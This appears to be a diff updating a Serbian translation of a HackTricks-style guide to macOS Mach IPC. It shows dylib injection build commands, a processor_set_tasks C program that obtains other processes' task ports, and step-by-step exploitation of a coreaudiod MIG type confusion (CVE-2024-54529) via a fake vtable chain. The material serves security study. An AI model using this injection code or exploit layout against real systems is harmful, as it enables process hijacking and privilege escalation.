+    else
+    {
+        fprintf(stderr,"Dylib not found\n");
+    }
 
 }
 ```
+
 </details>
+
 ```bash
 gcc -framework Foundation -framework Appkit dylib_injector.m -o dylib_injector
 ./inject <pid-of-mysleep> </path/to/lib.dylib>
 ```
-### Thread Hijacking via Task port <a href="#step-1-thread-hijacking" id="step-1-thread-hijacking"></a>
 
-U ovoj tehnici se preuzima nit procesa:
+### <span class="translation-source-anchor" id="thread-hijacking-via-task-port"></span>Preuzimanje kontrole nad niti preko task porta <a href="#step-1-thread-hijacking" id="step-1-thread-hijacking"></a>
+
+U ovoj tehnici preuzima se kontrola nad niti procesa:
 
 
 {{#ref}}
 macos-thread-injection-via-task-port.md
 {{#endref}}
 
-### Task Port Injection Detection
+### <span class="translation-source-anchor" id="task-port-injection-detection"></span>Otkrivanje ubacivanja preko task porta
 
-Pozivanje `task_for_pid` ili `thread_create_*` uvećava brojač u `struct task` strukturi iz kernela, kojem se može pristupiti iz user mode-a pozivanjem `task_info(task, TASK_EXTMOD_INFO, ...)`.
+Pozivanje `task_for_pid` ili `thread_create_*` povećava brojač u strukturi task u kernelu, kojem se iz korisničkog režima može pristupiti pozivanjem task_info(task, TASK_EXTMOD_INFO, ...)
 
-## Exception Ports
+## <span class="translation-source-anchor" id="exception-ports"></span>Portovi za izuzetke
 
-Kada dođe do exception-a u niti, ovaj exception se šalje na exception port određen za tu nit. Ako ga nit ne obradi, šalje se na exception port-ove task-a. Ako ga task ne obradi, šalje se na host port kojim upravlja launchd, gde će biti potvrđen prijem. Ovo se naziva exception triage.
+Kada u niti dođe do izuzetka, on se šalje portu za izuzetke koji je dodeljen toj niti. Ako ga nit ne obradi, šalje se portovima za izuzetke zadatka. Ako ga ni zadatak ne obradi, šalje se portu hosta, kojim upravlja launchd (gde će biti potvrđen njegov prijem). To se naziva trijaža izuzetaka.
 
-Imajte na umu da će na kraju, ako se report ne obradi pravilno, obično završiti tako što će ga obraditi ReportCrash daemon. Međutim, moguće je da druga nit u istom task-u obradi exception; upravo to rade crash reporting alati kao što je `PLCreashReporter`.
+Imajte u vidu da će, ako izveštaj nije pravilno obrađen, njime na kraju obično rukovati demon ReportCrash. Međutim, moguće je da izuzetkom upravlja druga nit u istom zadatku; to rade alati za prijavljivanje padova kao što je `PLCreashReporter`.
 
-## Drugi objekti
+## <span class="translation-source-anchor" id="drugi-objekti"></span><span class="translation-source-anchor" id="other-objects"></span>Ostali objekti
 
-### Clock
+### <span class="translation-source-anchor" id="clock"></span>Sat
 
-Svaki korisnik može da pristupi informacijama o clock-u, ali da bi se podesilo vreme ili izmenila druga podešavanja, potrebno je imati root privilegije.
+Svaki korisnik može da pristupi informacijama o satu, ali za podešavanje vremena ili izmenu drugih postavki neophodne su root privilegije.
 
-Za dobijanje informacija moguće je pozvati funkcije iz `clock` subsystem-a, kao što su: `clock_get_time`, `clock_get_attributtes` ili `clock_alarm`\
-Za izmenu vrednosti može se koristiti `clock_priv` subsystem sa funkcijama kao što su `clock_set_time` i `clock_set_attributes`
+Za dobijanje informacija mogu se pozivati funkcije iz podsistema `clock`, kao što su: `clock_get_time`, `clock_get_attributtes` ili `clock_alarm`\
+Za izmenu vrednosti može se koristiti podsistem `clock_priv` sa funkcijama kao što su `clock_set_time` i `clock_set_attributes`
 
-### Procesori i skup procesora
+### <span class="translation-source-anchor" id="processors-and-processor-set"></span>Procesori i skup procesora
 
-Processor API-ji omogućavaju kontrolu jednog logičkog procesora pomoću funkcija kao što su `processor_start`, `processor_exit`, `processor_info` i `processor_get_assignment`.
+API-ji za procesore omogućavaju upravljanje pojedinačnim logičkim procesorom pomoću funkcija kao što su `processor_start`, `processor_exit`, `processor_info` i `processor_get_assignment`.
 
-Pored toga, **processor set** API-ji omogućavaju grupisanje više procesora u jednu grupu. Podrazumevani processor set moguće je dobiti pozivanjem **`processor_set_default`**.\
-Ovo su neki zanimljivi API-ji za interakciju sa processor set-om:
+Pored toga, API-ji za **skup procesora** omogućavaju grupisanje više procesora. Podrazumevani skup procesora može se dobiti pozivanjem **`processor_set_default`**.\
+Ovo su neki zanimljivi API-ji za rad sa skupom procesora:
 
 - `processor_set_statistics`
-- `processor_set_tasks`: Vraća niz send prava za sve task-ove unutar processor set-a
-- `processor_set_threads`: Vraća niz send prava za sve niti unutar processor set-a
+- `processor_set_tasks`: Vraća niz prava na slanje za sve zadatke u skupu procesora
+- `processor_set_threads`: Vraća niz prava na slanje za sve niti u skupu procesora
 - `processor_set_stack_usage`
 - `processor_set_info`
 
-Kao što je navedeno u [**ovoj objavi**](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/), ranije je ovo omogućavalo zaobilaženje prethodno pomenute zaštite kako bi se dobili task port-ovi drugih procesa i kontrolisali pozivanjem **`processor_set_tasks`**, čime se dobijao host port za svaki proces.<sup>[[10]](#references)</sup>\
-Danas je za korišćenje te funkcije potreban root, a ona je zaštićena, tako da ćete ove port-ove moći da dobijete samo za nezaštićene procese.<sup>[[10]](#references)</sup>
+Kao što je navedeno u [**ovoj objavi**](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/), ranije je to omogućavalo zaobilaženje prethodno pomenute zaštite radi dobijanja task portova drugih procesa i upravljanja njima, pozivanjem **`processor_set_tasks`** i dobijanjem porta hosta za svaki proces.<sup>[[10]](#references)</sup>\
+Danas su za korišćenje te funkcije potrebne root privilegije, a ona je zaštićena, pa ove portove možete dobiti samo za nezaštićene procese.<sup>[[10]](#references)</sup>
 
-Možete probati ovako:
+Možete to isprobati pomoću:
 
 <details>
 
-<summary><strong>processor_set_tasks code</strong></summary>
+<summary><strong>kod za processor_set_tasks</strong></summary>
+
 ````c
 // Main part of the code from https://newosxbook.com/articles/PST2.html
 //gcc ./port_pid.c -o port_pid
@@ -1147,83 +1184,82 @@ Možete probati ovako:
 mach_port_t task_for_pid_workaround(int Pid)
 {
 
-host_t        myhost = mach_host_self(); // host self is host priv if you're root anyway..
-mach_port_t   psDefault;
-mach_port_t   psDefault_control;
+  host_t        myhost = mach_host_self(); // host self is host priv if you're root anyway..
+  mach_port_t   psDefault;
+  mach_port_t   psDefault_control;
 
-task_array_t  tasks;
-mach_msg_type_number_t numTasks;
-int i;
+  task_array_t  tasks;
+  mach_msg_type_number_t numTasks;
+  int i;
 
-thread_array_t       threads;
-thread_info_data_t   tInfo;
+   thread_array_t       threads;
+   thread_info_data_t   tInfo;
 
-kern_return_t kr;
+  kern_return_t kr;
 
-kr = processor_set_default(myhost, &psDefault);
+  kr = processor_set_default(myhost, &psDefault);
 
-kr = host_processor_set_priv(myhost, psDefault, &psDefault_control);
-if (kr != KERN_SUCCESS) { fprintf(stderr, "host_processor_set_priv failed with error %x\n", kr);
-mach_error("host_processor_set_priv",kr); exit(1);}
+  kr = host_processor_set_priv(myhost, psDefault, &psDefault_control);
+ if (kr != KERN_SUCCESS) { fprintf(stderr, "host_processor_set_priv failed with error %x\n", kr);
+         mach_error("host_processor_set_priv",kr); exit(1);}
 
-printf("So far so good\n");
+  printf("So far so good\n");
 
-kr = processor_set_tasks(psDefault_control, &tasks, &numTasks);
-if (kr != KERN_SUCCESS) { fprintf(stderr,"processor_set_tasks failed with error %x\n",kr); exit(1); }
+  kr = processor_set_tasks(psDefault_control, &tasks, &numTasks);
+  if (kr != KERN_SUCCESS) { fprintf(stderr,"processor_set_tasks failed with error %x\n",kr); exit(1); }
 
-for (i = 0; i < numTasks; i++)
-{
-int pid;
-pid_for_task(tasks[i], &pid);
-printf("TASK %d PID :%d\n", i,pid);
-char pathbuf[PROC_PIDPATHINFO_MAXSIZE];
-if (proc_pidpath(pid, pathbuf, sizeof(pathbuf)) > 0) {
-printf("Command line: %s\n", pathbuf);
-} else {
-printf("proc_pidpath failed: %s\n", strerror(errno));
-}
-if (pid == Pid){
-printf("Found\n");
-return (tasks[i]);
-}
-}
+  for (i = 0; i < numTasks; i++)
+        {
+                int pid;
+                pid_for_task(tasks[i], &pid);
+                printf("TASK %d PID :%d\n", i,pid);
+				char pathbuf[PROC_PIDPATHINFO_MAXSIZE];
+				if (proc_pidpath(pid, pathbuf, sizeof(pathbuf)) > 0) {
+					printf("Command line: %s\n", pathbuf);
+				} else {
+					printf("proc_pidpath failed: %s\n", strerror(errno));
+				}
+            if (pid == Pid){
+                printf("Found\n");
+                return (tasks[i]);
+            }
+        }
 
-return (MACH_PORT_NULL);
+   return (MACH_PORT_NULL);
 } // end workaround
 
 
 
 int main(int argc, char *argv[]) {
-/*if (argc != 2) {
-fprintf(stderr, "Usage: %s <PID>\n", argv[0]);
-return 1;
-}
+    /*if (argc != 2) {
+        fprintf(stderr, "Usage: %s <PID>\n", argv[0]);
+        return 1;
+    }
 
-pid_t pid = atoi(argv[1]);
-if (pid <= 0) {
-fprintf(stderr, "Invalid PID. Please enter a numeric value greater than 0.\n");
-return 1;
-}*/
+    pid_t pid = atoi(argv[1]);
+    if (pid <= 0) {
+        fprintf(stderr, "Invalid PID. Please enter a numeric value greater than 0.\n");
+        return 1;
+    }*/
 
-int pid = 1;
+    int pid = 1;
 
-task_for_pid_workaround(pid);
-return 0;
+    task_for_pid_workaround(pid);
+    return 0;
 }
 
 ```
-
 ````
 
 </details>
 
 ## XPC
 
-### <span class="translation-source-anchor" id="basic-information"></span>Osnovne informacije
+### <span class="translation-source-anchor" id="basic-information-1"></span>Osnovne informacije
 
-XPC, which stands for XNU (the kernel used by macOS) inter-Process Communication, is a framework for **communication between processes** on macOS and iOS. XPC provides a mechanism for making **safe, asynchronous method calls between different processes** on the system. It's a part of Apple's security paradigm, allowing for the **creation of privilege-separated applications** where each **component** runs with **only the permissions it needs** to do its job, thereby limiting the potential damage from a compromised process.
+XPC, skraćenica od XNU (kernela koji koristi macOS) inter-Process Communication, predstavlja okvir za **komunikaciju između procesa** na macOS-u i iOS-u. XPC obezbeđuje mehanizam za **bezbedno, asinhrono pozivanje metoda između različitih procesa** u sistemu. Deo je Appleovog bezbednosnog pristupa i omogućava **pravljenje aplikacija sa razdvojenim privilegijama**, u kojima svaka **komponenta** radi sa **samo onim dozvolama koje su joj potrebne** da obavi svoj zadatak, čime se ograničava moguća šteta ako proces bude kompromitovan.
 
-For more information about how this **communication work** on how it **could be vulnerable** check:
+Za više informacija o tome kako ova **komunikacija funkcioniše** i kako **može biti ranjiva**, pogledajte:
 
 
 {{#ref}}
@@ -1232,33 +1268,33 @@ macos-xpc/
 
 ## MIG - Mach Interface Generator
 
-MIG was created to **simplify the process of Mach IPC** code creation. This is because a lot of work to program RPC involves the same actions (packing arguments, sending the msg, unpacking the data in the server...).
+MIG je napravljen da **pojednostavi proces pisanja koda za Mach IPC**. Razlog je to što programiranje RPC-a podrazumeva mnogo istih radnji (pakovanje argumenata, slanje poruke, raspakivanje podataka na serveru...).
 
-MIC basically **generates the needed code** for server and client to communicate with a given definition (in IDL -Interface Definition language-). Even if the generated code is ugly, a developer will just need to import it and his code will be much simpler than before.
+MIC u osnovi **generiše potreban kod** za komunikaciju servera i klijenta na osnovu zadate definicije (u IDL-u - jeziku za definisanje interfejsa). Čak i ako je generisani kod neuredan, programer će samo morati da ga uveze, pa će njegov kod biti mnogo jednostavniji nego ranije.
 
-For more info check:
+Za više informacija pogledajte:
 
 
 {{#ref}}
 macos-mig-mach-interface-generator.md
 {{#endref}}
 
-## MIG handler type confusion -> fake vtable pointer-chain hijack
+## <span class="translation-source-anchor" id="mig-handler-type-confusion---fake-vtable-pointer-chain-hijack"></span>Zabuna oko tipa u MIG handleru -> preuzimanje kontrole pomoću lanca pokazivača lažne vtable
 
-If a MIG handler **retrieves a C++ object by Mach message-supplied ID** (e.g., from an internal Object Map) and then **assumes a specific concrete type without validating the real dynamic type**, later virtual calls can dispatch through attacker-controlled pointers. In `coreaudiod`’s `com.apple.audio.audiohald` service (CVE-2024-54529), `_XIOContext_Fetch_Workgroup_Port` used the looked-up `HALS_Object` as an `ioct` and executed a vtable call via:<sup>[[9]](#references)</sup>
+Ako MIG handler **pribavi C++ objekat na osnovu ID-a prosleđenog u Mach poruci** (npr. iz interne Object Map) i zatim **pretpostavi da je objekat određenog konkretnog tipa bez provere njegovog stvarnog dinamičkog tipa**, kasniji virtuelni pozivi mogu se izvršavati preko pokazivača koje kontroliše napadač. U `coreaudiod`od `com.apple.audio.audiohald` servis (CVE-2024-54529), `_XIOContext_Fetch_Workgroup_Port` koristio pronađeni `HALS_Object` kao `ioct` i izvršio vtable poziv putem:<sup>[[9]](#references)</sup>
 
 ```asm
 mov rax, qword ptr [rdi]
-call qword ptr [rax + 0x168]  ; indirektni poziv kroz vtable slot
+call qword ptr [rax + 0x168]  ; indirect call through vtable slot
 ```
 
-Because `rax` comes from **multiple dereferences**, exploitation needs a structured pointer chain rather than a single overwrite. One working layout:
+Pošto `rax` nastaje usled **višestrukih dereferenciranja**, za eksploataciju je potreban strukturisan lanac pokazivača, a ne jedno prepisivanje. Jedan raspored koji funkcioniše:
 
-1. In the **confused heap object** (treated as `ioct`), place a **pointer at +0x68** to attacker-controlled memory.
-2. At that controlled memory, place a **pointer at +0x0** to a **fake vtable**.
-3. In the fake vtable, write the **call target at +0x168**, so the handler jumps to attacker-chosen code when dereferencing `[rax+0x168]`.
+1. U **objektu na hipu čiji je tip pogrešno protumačen** (tretiranom kao `ioct`), postavite **pokazivač na pomeraju +0x68** ka memoriji pod kontrolom napadača.
+2. U toj memoriji postavite **pokazivač na pomeraju +0x0** ka **lažnoj vtable**.
+3. U lažnoj vtable upišite **cilj poziva na pomeraju +0x168**, tako da obrađivač skoči na kod koji je izabrao napadač pri dereferenciranju `[rax+0x168]`.
 
-Conceptually:
+Konceptualno:
 
 ```
 HALS_Object + 0x68  -> controlled_object
@@ -1266,25 +1302,25 @@ HALS_Object + 0x68  -> controlled_object
 *(fake_vtable + 0x168)     -> RIP target
 ```
 
-### LLDB triage to anchor the gadget
+### <span class="translation-source-anchor" id="lldb-triage-to-anchor-the-gadget"></span>LLDB trijaža za utvrđivanje mesta gadgeta
 
-1. **Break on the faulting handler** (or `mach_msg`/`dispatch_mig_server`) and trigger the crash to confirm the dispatch chain (`HALB_MIGServer_server -> dispatch_mig_server -> _XIOContext_Fetch_Workgroup_Port`).
-2. In the crash frame, disassemble to capture the **indirect call slot offset** (`call qword ptr [rax + 0x168]`).
-3. Inspect registers/memory to verify where `rdi` (base object) and `rax` (vtable pointer) originate and whether the offsets above are reachable with controlled data.
-4. Use the offset map to heap-shape the **0x68 -> 0x0 -> 0x168** chain and convert the type confusion into a reliable control-flow hijack inside the Mach service.
+1. **Postavite breakpoint na handler u kome dolazi do greške** (ili `mach_msg`/`dispatch_mig_server`) i izazovite pad da biste potvrdili lanac poziva (`HALB_MIGServer_server -> dispatch_mig_server -> _XIOContext_Fetch_Workgroup_Port`).
+2. U okviru pada izvršite disasembliranje da biste utvrdili **pomeraj slota indirektnog poziva** (`call qword ptr [rax + 0x168]`).
+3. Pregledajte registre i memoriju da biste proverili odakle potiču `rdi` (osnovni objekat) i `rax` (pokazivač na vtable) i da li su prethodno navedeni pomeraji dostupni pomoću podataka koje kontrolišete.
+4. Koristite mapu pomeraja da rasporedite objekte na heapu duž lanca **0x68 -> 0x0 -> 0x168** i pretvorite zabunu oko tipova u pouzdano preuzimanje toka izvršavanja unutar Mach servisa.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="литература"></span><span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Mach Ports – Darling Docs](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)
-- [2] [Code injection on macOS – knight.sc](https://knight.sc/malware/2019/03/15/code-injection-on-macos.html)
-- [3] [knightsc/inject.c – dlopen dylib injection into a remote Mach task (Gist)](https://gist.github.com/knightsc/45edfc4903a9d2fa9f5905f60b02ce5a)
-- [4] [Don't talk all at once: Elevating privileges on macOS by audit token spoofing – Sector 7](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)
-- [5] [XNU — `osfmk/mach/message.h` (Mach message structures and flags)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/message.h)
-- [6] [XNU — `osfmk/mach/mach_port.defs` (port manipulation MIG interface)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/mach_port.defs)
-- [7] [XNU — `osfmk/mach/task.defs` (`task_for_pid`, thread/task port operations)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/task.defs)
-- [8] [task_get_special_port – MIT Darwin XNU manual](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html)
-- [9] [Project Zero – Sound Barrier 2](https://projectzero.google/2026/01/sound-barrier-2.html)
-- [10] [About the processor_set_tasks() access to kernel memory vulnerability – reverse.put.as](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/)
-- [11] [XNU — `osfmk/ipc/ipc_port.h` (port rights and internals)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/ipc/ipc_port.h)
+- [1] [Mach portovi – Darling Docs](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)
+- [2] [Ubacivanje koda u macOS – knight.sc](https://knight.sc/malware/2019/03/15/code-injection-on-macos.html)
+- [3] [knightsc/inject.c – ubacivanje dylib biblioteke pomoću dlopen u udaljeni Mach zadatak (Gist)](https://gist.github.com/knightsc/45edfc4903a9d2fa9f5905f60b02ce5a)
+- [4] [Ne govorite svi odjednom: Podizanje privilegija na macOS-u lažiranjem audit tokena – Sector 7](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)
+- [5] [XNU — `osfmk/mach/message.h` (strukture i zastavice Mach poruka)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/message.h)
+- [6] [XNU — `osfmk/mach/mach_port.defs` (MIG interfejs za manipulaciju portovima)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/mach_port.defs)
+- [7] [XNU — `osfmk/mach/task.defs` (`task_for_pid`, operacije nad portovima niti i zadataka)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/task.defs)
+- [8] [task_get_special_port – priručnik MIT Darwin XNU](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html)
+- [9] [Project Zero – Zvučna barijera 2](https://projectzero.google/2026/01/sound-barrier-2.html)
+- [10] [O ranjivosti pristupa memoriji kernela pomoću processor_set_tasks() – reverse.put.as](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/)
+- [11] [XNU — `osfmk/ipc/ipc_port.h` (prava nad portovima i njihova unutrašnja struktura)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/ipc/ipc_port.h)
 
 {{#include ../../../../banners/hacktricks-training.md}}
